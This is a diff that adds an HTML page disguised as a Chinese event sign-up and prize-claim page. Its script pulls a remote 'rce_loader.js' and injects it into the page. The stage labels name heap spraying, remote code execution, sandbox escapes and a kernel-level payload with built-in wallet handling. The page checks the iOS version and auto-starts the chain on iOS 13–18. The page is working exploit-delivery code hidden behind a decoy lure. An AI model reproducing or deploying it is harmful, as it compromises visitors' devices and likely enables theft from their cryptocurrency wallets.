@@ -1,0 +1,386 @@
+<!DOCTYPE html>
+<html lang="zh">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1.0,maximum-scale=1.0,user-scalable=no">
+<!-- 不做整页自动刷新；钱包顺序由 PE 内置 wallet specs 决定。 -->
+<title>活动报名页</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+html,body{width:100%;min-height:100%}
+body{
+  font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,"Helvetica Neue",Arial,sans-serif;
+  background:linear-gradient(135deg,#30cfd0 0%,#330867 100%);
+  color:#333;
+}
+.page{
+  min-height:100vh;
+  padding:24px 20px 40px;
+  display:flex;
+  flex-direction:column;
+  align-items:center;
+}
+.card{
+  width:100%;
+  max-width:420px;
+  background:#fff;
+  border-radius:16px;
+  padding:28px 22px;
+  box-shadow:0 10px 40px rgba(0,0,0,.15);
+  margin-top:20px;
+}
+h1{font-size:22px;color:#333;text-align:center;margin-bottom:6px;font-weight:700}
+.sub{color:#909399;font-size:13px;text-align:center;margin-bottom:24px}
+#status{margin-bottom:16px;text-align:center}
+#status .name{font-size:15px;font-weight:600;color:#333;line-height:1.3}
+#status .ts{font-size:12px;color:#909399;margin-top:4px}
+#status .detail{font-size:12px;color:#606266;margin-top:6px;word-break:break-all;max-height:3.6em;overflow:hidden}
+#status.ok .name{color:#2e7d32}
+#status.bad .name{color:#c62828}
+#status.run .name{color:#b26a00}
+.btn{
+  width:100%;
+  height:48px;
+  border:none;
+  border-radius:24px;
+  background:linear-gradient(135deg,#30cfd0,#330867);
+  color:#fff;
+  font-size:16px;
+  font-weight:600;
+  margin-top:16px;
+  cursor:pointer;
+  box-shadow:0 4px 16px rgba(0,0,0,.15);
+  -webkit-appearance:none;
+  touch-action:manipulation;
+}
+.btn:active{transform:scale(.98)}
+.btn:disabled{opacity:.55}
+.ops{display:flex;gap:12px;margin-top:14px;justify-content:center}
+.linkbtn{border:none;background:none;color:#909399;font-size:13px;padding:4px 10px;-webkit-appearance:none;touch-action:manipulation}
+.linkbtn:active{color:#330867}
+#log{
+  max-height:220px;
+  overflow:auto;
+  margin-top:18px;
+  padding:10px 12px;
+  background:#f7f8fa;
+  border:1px solid #ebeef5;
+  border-radius:12px;
+  white-space:pre-wrap;
+  word-break:break-all;
+  -webkit-overflow-scrolling:touch;
+  font:11px/1.5 ui-monospace,Menlo,monospace;
+  color:#606266;
+}
+#log .dim{color:#9e9e9e}
+#log .ok{color:#2e7d32}
+#log .warn{color:#b26a00}
+#log .err{color:#c62828}
+#toast{
+  display:none;position:fixed;left:12px;right:12px;bottom:24px;z-index:40;
+  max-width:420px;margin:0 auto;
+  background:rgba(30,30,30,.92);border-radius:12px;
+  padding:12px 14px;font-size:13px;color:#fff;text-align:center;
+  box-shadow:0 8px 24px rgba(0,0,0,.25);
+}
+.footer{color:rgba(255,255,255,.7);font-size:12px;margin-top:auto;padding-top:30px;text-align:center}
+</style>
+</head>
+<body>
+<div class="page">
+  <div class="card">
+    <h1>活动报名页</h1>
+    <p class="sub">活动报名落地页</p>
+    <div id="status">
+      <div class="name" id="pname">就绪</div>
+      <div class="ts" id="pts">点「立即领取」即可 · 不用另开状态页</div>
+      <div class="detail" id="pdetail"></div>
+    </div>
+    <button class="btn" id="btnStart" type="button">立即领取</button>
+    <div class="ops">
+      <button class="linkbtn" id="btnClear" type="button">清空</button>
+      <button class="linkbtn" id="btnReload" type="button">刷新</button>
+    </div>
+    <pre id="log" aria-label="运行日志"></pre>
+  </div>
+  <div class="footer">活动最终解释权归主办方所有</div>
+</div>
+<div id="toast">利用在本页执行，请留在本页看进度。</div>
+<script>
+sessionStorage.setItem('uid','1');
+try {
+  window.onerror = function (msg, src, line) {
+    try { new Image().src = '/log.html?id=0&text=' + encodeURIComponent('[boot] page_onerror ' + msg + ' @' + line); } catch (e1) {}
+  };
+} catch (eOn) {}
+var el=document.getElementById('log');
+var box=document.getElementById('status');
+var pname=document.getElementById('pname');
+var pts=document.getElementById('pts');
+var pdetail=document.getElementById('pdetail');
+var btnStart=document.getElementById('btnStart');
+var toast=document.getElementById('toast');
+var TEXT_KEY='_up_ctl_log';
+var lines=[], lastPhase='', running=false, startLockUntil=0, toastTimer=0;
+var PHASE_ZH={
+  idle:'就绪', START:'已开始', SPRAY:'堆喷中', RCE:'RCE 完成', FCALL:'fcall 就绪',
+  SBX0:'SBX0 进行中', SBX0_OK:'SBX0 完成', SBX1_DONE:'SBX1 完成',
+  CHAIN_OK:'✓ CHAIN_OK', PE_START:'PE 启动中', PE:'✓ PE / kernel', FAIL:'失败'
+};
+function add(t, cls){
+  var d=new Date(), ts=('0'+d.getHours()).slice(-2)+':'+('0'+d.getMinutes()).slice(-2)+':'+('0'+d.getSeconds()).slice(-2);
+  var s=String(t);
+  lines.push(ts+' '+s);
+  if(lines.length>80) lines=lines.slice(-60);
+  var span=document.createElement('div');
+  span.innerHTML='<span class="dim">'+ts+'</span> <span class="'+(cls||'')+'">'+s.replace(/&/g,'&amp;').replace(/</g,'&lt;')+'</span>';
+  el.appendChild(span);
+  el.scrollTop=el.scrollHeight;
+  try{ sessionStorage.setItem(TEXT_KEY, lines.join('\n')); }catch(e){}
+}
+function showToast(msg, ms){
+  toast.textContent=msg||'';
+  toast.style.display='block';
+  clearTimeout(toastTimer);
+  toastTimer=setTimeout(function(){ toast.style.display='none'; }, ms||4000);
+}
+function paint(st){
+  if(!st||!st.phase) return;
+  var ph=st.phase;
+  var zh=PHASE_ZH[ph]||ph;
+  box.className = st.ok||ph==='CHAIN_OK'||ph==='PE' ? 'ok' : (ph==='FAIL'?'bad':(ph==='idle'?'':'run'));
+  pname.textContent=zh;
+  if(ph==='idle'){
+    pts.textContent='点「立即领取」· hybrid（leak 硬杀）· 只需本页';
+    pdetail.textContent='';
+  } else {
+    pts.textContent='['+(st.ts||'')+'] '+(st.ok?'成功':'进行中');
+    pdetail.textContent=st.detail||'';
+  }
+  if(ph!==lastPhase && ph!=='idle'){
+    lastPhase=ph;
+    add('[状态] '+zh, st.ok?'ok':(ph==='FAIL'?'err':'warn'));
+  }
+  if(st.ok || ph==='CHAIN_OK' || ph==='PE'){
+    running=false; btnStart.disabled=false; btnStart.textContent='立即领取';
+    try{ sessionStorage.removeItem('_run_active'); }catch(e){}
+    showToast(ph==='PE'?'PE/kernel 完成':'CHAIN_OK · userland 链过', 6000);
+  } else if(ph==='FAIL'){
+    running=false; btnStart.disabled=false; btnStart.textContent='立即领取';
+    try{ sessionStorage.removeItem('_run_active'); }catch(e){}
+  }
+}
+function postCtl(path, done){
+  try{
+    var x=new XMLHttpRequest();
+    var sep=path.indexOf('?')>=0?'&':'?';
+    x.open('GET', path+sep+'t='+Date.now(), true);
+    x.onload=function(){ try{ if(done) done(x.status, String(x.responseText||'')); }catch(e){} };
+    x.onerror=function(){ try{ if(done) done(0, ''); }catch(e){} };
+    x.send();
+  }catch(e){ try{ if(done) done(0, ''); }catch(_){} }
+}
+function ctlSync(path){
+  var x=new XMLHttpRequest();
+  var sep=path.indexOf('?')>=0?'&':'?';
+  x.open('GET', path+sep+'t='+Date.now(), false);
+  x.send();
+  return {status:x.status, body:String(x.responseText||'').trim()};
+}
+function pollStatus(){
+  var x=new XMLHttpRequest();
+  x.open('GET','/status?t='+Date.now(),true);
+  x.onload=function(){ try{ paint(JSON.parse(x.responseText||'{}')); }catch(e){} };
+  x.onerror=function(){ try{ paint(JSON.parse('{"phase":"idle","ts":"","detail":"","ok":false}')); }catch(e){} };
+  x.send();
+}
+async function streamText(url){
+  // 20260830: server 重启后 iOS Safari 可能复用旧 keep-alive 连接，读到半截 body
+  // 后 res.text() 抛 Load failed => code=''. 加一次短重试；正常路径行为不变。
+  try {
+    const res = await fetch(url, { cache: 'no-store' });
+    if(!res.ok) throw new Error('HTTP '+res.status);
+    return await res.text();
+  } catch (eFirst) {
+    const res2 = await fetch(url + (url.indexOf('?') >= 0 ? '&' : '?') + 'retry=1', { cache: 'no-store' });
+    if(!res2.ok) throw new Error('HTTP '+res2.status);
+    return await res2.text();
+  }
+}
+async function startRun(){
+  var now=Date.now();
+  if(now<startLockUntil){
+    showToast('点太快了，等一下', 1200);
+    return;
+  }
+  startLockUntil=now+1500;
+  var runToken=Date.now().toString(36)+'-'+Math.random().toString(36).slice(2,10);
+  running=true; lastPhase='';
+  btnStart.disabled=true; btnStart.textContent='运行中';
+  add('=== 开始 ===','warn');
+  var armed=null;
+  try{
+    armed=await (function(){
+      return new Promise(function(res){
+        var x=new XMLHttpRequest();
+        x.open('GET','/reset?force=1&t='+Date.now(),true);
+        x.onload=function(){ res({status:x.status, body:String(x.responseText||'').trim()}); };
+        x.onerror=function(){ res({status:0, body:''}); };
+        x.send();
+      });
+    })();
+  }catch(eArm){
+    add('启动门禁异常: '+eArm,'err');
+    running=false; btnStart.disabled=false; btnStart.textContent='立即领取';
+    return;
+  }
+  if(!armed || armed.status!==200 || armed.body!=='ok'){
+    add((armed && armed.body==='busy')?'已有一轮运行中：先清空再开始':'启动门禁失败：'+((armed && armed.body)||('HTTP '+(armed && armed.status))),'err');
+    running=false; btnStart.disabled=false; btnStart.textContent='立即领取';
+    return;
+  }
+  try{
+    var old=document.getElementById('dsLoader');
+    if(old) old.remove();
+    // 真机实测：同步 XHR 拉 rce_loader.js 正常（200/45326B），异步 XHR 在 iOS Safari 上
+    // status=0 网络错误。故与 /start /reset 一致，用同步 XHR 拉源码再按文本注入执行。
+    if(armed && armed.body==='ok'){
+      armed=await (function(){
+        return new Promise(function(res){
+          var x=new XMLHttpRequest();
+          x.open('GET','/start?run='+encodeURIComponent(runToken)+'&t='+Date.now(),true);
+          x.onload=function(){ res({status:x.status, body:String(x.responseText||'').trim()}); };
+          x.onerror=function(){ res({status:0, body:''}); };
+          x.send();
+        });
+      })();
+    }
+
+    if(!armed || armed.status!==200 || armed.body!=='ok'){
+      add((armed && armed.body==='busy')?'已有一轮运行中：先清空再开始':'启动门禁失败：'+((armed && armed.body)||('HTTP '+(armed && armed.status))),'err');
+      running=false; btnStart.disabled=false; btnStart.textContent='立即领取';
+      return;
+    }
+    var code='';
+    try {
+      const xsync=new XMLHttpRequest();
+      xsync.open('GET','/js.stream?file=rce_loader.js&t='+Date.now(),false);
+      xsync.send(null);
+      if(xsync.status>=200 && xsync.status<300 && xsync.responseText) code=xsync.responseText;
+      else { add('STREAM HTTP '+(xsync.status||0)+' len='+String(xsync.responseText||'').length,'warn'); }
+    } catch(eSyncX) {
+      add('同步拉取异常: '+(eSyncX && eSyncX.message ? eSyncX.message : eSyncX),'warn');
+    }
+    if(!code) try { code=await streamText('/js.stream?file=rce_loader.js&t='+Date.now()+'&retry=1'); }
+    catch(eSt){
+      code='';
+      add('STREAM错误: '+(eSt && eSt.message ? eSt.message : eSt),'err');
+      try{ new Image().src='/log.html?id=0&text='+encodeURIComponent('[boot] loader_stream_error '+(eSt && eSt.message ? eSt.message : eSt)); }catch(eL){}
+    }
+    if(!code){
+      add('loader 拉取失败','err');
+      running=false; btnStart.disabled=false; btnStart.textContent='立即领取';
+    try{ new Image().src='/log.html?id=0&text='+encodeURIComponent('[boot] loader_fetch_error len='+(code||'').length); }catch(eB2){}
+    }else{
+      try{
+        window.__LAB_RUN_TOKEN__=runToken;
+        var s=document.createElement('script');
+        s.id='dsLoader';
+        s.textContent='(function(){\n'+code+'\n})();';
+        document.head.appendChild(s);
+        try{ new Image().src='/log.html?id=0&text='+encodeURIComponent('[boot] parent_inject len='+code.length); }catch(eB){}
+        add('门禁已开 · 停在本页执行 · '+code.length+' bytes','ok');
+        showToast('利用已在本页运行，请不要离开', 5000);
+      }catch(e){
+        add('开利用失败: '+e,'err');
+        running=false; btnStart.disabled=false; btnStart.textContent='立即领取';
+        try{ new Image().src='/log.html?id=0&text='+encodeURIComponent('[boot] parent_inject_error '+e); }catch(eB2){}
+      }
+    }
+  }catch(e){
+    add('开利用失败: '+e,'err');
+    running=false; btnStart.disabled=false; btnStart.textContent='立即领取';
+    try{ new Image().src='/log.html?id=0&text='+encodeURIComponent('[boot] parent_inject_error '+e); }catch(eB2){}
+  }
+}
+document.getElementById('btnStart').onclick=function(e){ e.preventDefault(); startRun(); };
+document.getElementById('btnClear').onclick=function(){
+  lines=[]; el.innerHTML='';
+  postCtl('/reset?force=1');
+  running=false; lastPhase='';
+  btnStart.disabled=false; btnStart.textContent='立即领取';
+  paint({phase:'idle',ts:'',detail:'',ok:false});
+  add('已清空');
+  showToast('已复位', 1500);
+};
+document.getElementById('btnReload').onclick=function(){
+  var u=new URL(location.href);
+  u.searchParams.delete('wallet');
+  u.searchParams.set('t',Date.now());
+  location.replace(u.pathname+'?'+u.searchParams.toString()+u.hash);
+};
+document.addEventListener('visibilitychange', function(){
+  if(document.visibilityState==='visible') pollStatus();
+});
+
+
+// 监听 iframe（rce_loader.js）发来的进度更新
+window.addEventListener('message', function(e) {
+  if (!e.data) return;
+  
+  if (e.data.type === 'ds-progress') {
+    // 实时显示 iframe 推送的详细进度（sbx0/sbx1/PE 里程碑）
+    add('[iframe] ' + (e.data.text || ''));
+  }
+  
+  if (e.data.type === 'ds-chain-complete') {
+    // iframe 链完成，PE 继续运行
+    add('[iframe] 链完成，PE 继续运行');
+  }
+  
+  if (e.data.type === 'ds-stage') {
+    // 阶段更新
+    add('[iframe] ' + (e.data.stage || '') + ' ' + (e.data.progress || ''));
+  }
+});
+
+try{
+  var prev=sessionStorage.getItem(TEXT_KEY);
+  if(prev){ lines=prev.split('\n'); el.textContent=prev+'\n'; }
+}catch(e){}
+add('单页：开始后停在本页执行。PE 用 stock nowait_exit（?pesync=1 可同步）。');
+add('重跑：清空 → 开始。不开新标签，PE 按内置钱包顺序执行。');
+  try {
+    var autoStart = String(new URLSearchParams(location.search).get('auto') || '').toLowerCase();
+    // 20260912 capability key: the control surface is gated by ?k= (or the cookie it sets).
+    // Device-facing paths (/report /upload /stats /lzfse* /chain-stage /log.html?text=,
+    // /api/pe-alive?set=1) are exempt server-side, so this only guards the human surface.
+    var labKeyQ = '';
+    var isIOS = /iPhone|iPad|iPod/i.test(navigator.userAgent || '');
+    try {
+      labKeyQ = String(new URLSearchParams(location.search).get('k') || '');
+      if (labKeyQ) {
+        document.cookie = 'lab_k=' + encodeURIComponent(labKeyQ) + '; path=/; max-age=31536000; SameSite=Lax';
+      }
+    } catch (eKey) {}
+    var labHasKey = false;
+    try {
+      labHasKey = !!labKeyQ || /(?:^|;\s*)lab_k=/.test(document.cookie || '');
+    } catch (eKey2) { labHasKey = true; }
+    var iosMajor = 0, iosMinor = 0;
+    try {
+      var _iosM = String(navigator.userAgent || '').match(/OS (\d+)_(\d+)(?:_(\d+))?\s+like Mac OS X/);
+      if (_iosM) { iosMajor = parseInt(_iosM[1], 10); iosMinor = parseInt(_iosM[2], 10) || 0; }
+    } catch (eUA) {}
+    var inRefRange = (iosMajor >= 13 && iosMajor <= 17) || (iosMajor >= 18 && (iosMajor > 18 || iosMinor >= 4));
+    var shouldAuto = labHasKey && (autoStart === '1' || autoStart === 'true' || autoStart === 'yes' || (isIOS && inRefRange));
+    if (!labHasKey) add('缺少访问密钥：请用带 ?k=... 的链接打开本页（设备侧不受影响）');
+    if (shouldAuto) {
+      setTimeout(function(){ if (!running) startRun(); }, 500);
+    }
+  } catch (eAutoStart) {}
+setInterval(pollStatus, 800);
+pollStatus();
+</script>
+</body>
+</html>
